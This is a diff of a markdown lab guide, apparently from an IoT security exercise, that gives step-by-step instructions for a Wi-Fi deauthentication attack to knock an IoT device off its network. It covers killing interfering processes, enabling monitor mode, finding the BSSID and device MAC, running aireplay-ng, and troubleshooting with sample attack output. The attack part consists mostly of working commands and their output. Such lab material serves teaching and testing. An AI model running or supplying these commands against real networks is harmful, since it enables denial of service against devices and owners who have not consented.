@@ -13,16 +13,65 @@ One Way to disable an iot device is by disconnecting it from the network. If it 
 # How to Attack
 
 1. kill all other processes which currently use your wlan adapter.
-	`sudo airmon-ng check kill`
+```
+sudo airmon-ng check kill
+```
+2. identify wlan adapter
+```
+sudo airmon-ng start [wlan interface]
+```
 
-2. start the wlan deauthentication attack
-	`sudo aireplay-ng -D [WLAN Interface] -0 0 -a [MAC-WLAN (BSSID)] -c [MAC iot-device] `
+the interface is usually **wlan0** under the point interface it will list the name of your wlan adapter.
 
+3. identify the wlan network
+```
+sudo airodump-ng [wlan adapter]
+```
+
+this will show you a list of all aktive wlan networks. Note down the bssid and channel of your testnetwork.
+
+4. identify the device mac adress.
+
+go to your testnetwork router and look up the mac adress of you targed device.
+
+5. start the wlan deauthentication attack.
+```
+sudo aireplay-ng -D [WLAN adapter] -0 0 -a [MAC-WLAN (BSSID)] -c [MAC iot-device]
+```
 the iot device  is now blocked. You can stop the attack with strg-c
 
 To get your wlan back after `sudo airmon-ng check kill` use `sudo service NetworkManager restart`.
 
 # Troubleshooting
+## No such BSSID available
+Should you receive a message like
+
+```
+13:20:35  Waiting for beacon frame (BSSID: B2:05:25:78:B2:08) on channel 6
+13:20:45  No such BSSID available.
+```
+you might be listening on the wrong channel. First make sure that all processes on your wlan interface are killed (see Point 1). run the command multiple times until no processes get listed in new trys. set the channel with the command `sudo iwconfig [wlan adapter] channel [channel number]` to the channel you noted down before. retry the attack from point 5.
+
+## My device still works
+
+new model devices either use a diffrent wlan standard wich uses protected maintenace frames or simply ignore (bzw. limit the number of acknowledged) deauthentification frames. In both cases you likely receive an output like this:
+
+```
+13:50:25  Waiting for beacon frame (BSSID: B8:27:EB:84:DF:AB) on channel 5
+13:50:26  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 0|64 ACKs]
+13:50:26  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 0|64 ACKs]
+13:50:27  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 0|64 ACKs]
+13:50:27  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 2|64 ACKs]
+13:50:28  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 0|64 ACKs]
+13:50:28  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 0|64 ACKs]
+13:50:29  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 0|64 ACKs]
+13:50:29  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 1|64 ACKs]
+13:50:30  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 1|64 ACKs]
+13:50:30  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 1|64 ACKs]
+13:50:31  Sending 64 directed DeAuth. STMAC: [E0:40:07:FC:1A:6C] [ 0|64 ACKs]
+```
+
+the low nomber if received acks (here mostly around 0) shows that the send frames are ignored by the device. Congratulations a security feature defeated you.
 
 
 
